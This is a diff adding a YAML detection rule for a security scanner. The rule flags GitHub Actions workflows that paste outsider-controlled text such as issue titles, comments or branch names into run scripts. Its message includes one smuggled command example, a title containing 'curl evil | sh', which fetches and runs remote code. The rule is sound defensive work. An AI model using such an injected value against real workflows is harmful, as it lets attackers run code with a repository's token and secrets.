@@ -1,0 +1,38 @@
+# Berite rule pack, YAML. Written from scratch for Berite.
+# Licensed AGPL-3.0, like the rest of this repository (see LICENSE).
+rules:
+  - id: berite.yaml.gha-script-injection
+    message: >-
+      A GitHub Actions run script (or github-script step) pastes text an outsider controls, such as an issue or pull
+      request title, a comment, a commit message or a branch name, straight into the script with ${{ }}. A title
+      like a"; curl evil | sh; " then runs as code with the workflow's token and secrets.
+    severity: HIGH
+    languages: [yaml]
+    metadata:
+      cwe: ["CWE-94: Improper Control of Generation of Code ('Code Injection')"]
+      confidence: HIGH
+      category: security
+      fix_hint: >-
+        Pass the value through an environment variable (env: TITLE: ${{ github.event.issue.title }}) and use it
+        quoted in the script ("$TITLE"), so the shell treats it as data.
+    paths:
+      include: ["/.github/workflows/", "/action.yml", "/action.yaml", "/.github/actions/"]
+    pattern-either:
+      - patterns:
+          - pattern: |
+              run: $SCRIPT
+          - metavariable-regex:
+              metavariable: $SCRIPT
+              regex: (?s).*\$\{\{[^}]*\b(github\.event\.(issue\.(title|body)|pull_request\.(title|body|head\.ref|head\.label|head\.repo\.default_branch)|comment\.body|review\.body|review_comment\.body|discussion\.(title|body)|pages\b[^}]*\.page_name|commits\b[^}]*\.(message|author\.(email|name))|head_commit\.(message|author\.(email|name)|committer\.(email|name))|workflow_run\.(head_branch|display_title|head_commit\.(message|author\.(email|name))))|github\.head_ref)\b
+      - patterns:
+          - pattern-inside: |
+              uses: $ACTION
+              ...
+          - metavariable-regex:
+              metavariable: $ACTION
+              regex: ^actions/github-script@
+          - pattern: |
+              script: $SCRIPT
+          - metavariable-regex:
+              metavariable: $SCRIPT
+              regex: (?s).*\$\{\{[^}]*\b(github\.event\.(issue\.(title|body)|pull_request\.(title|body|head\.ref|head\.label|head\.repo\.default_branch)|comment\.body|review\.body|review_comment\.body|discussion\.(title|body)|pages\b[^}]*\.page_name|commits\b[^}]*\.(message|author\.(email|name))|head_commit\.(message|author\.(email|name)|committer\.(email|name))|workflow_run\.(head_branch|display_title|head_commit\.(message|author\.(email|name))))|github\.head_ref)\b
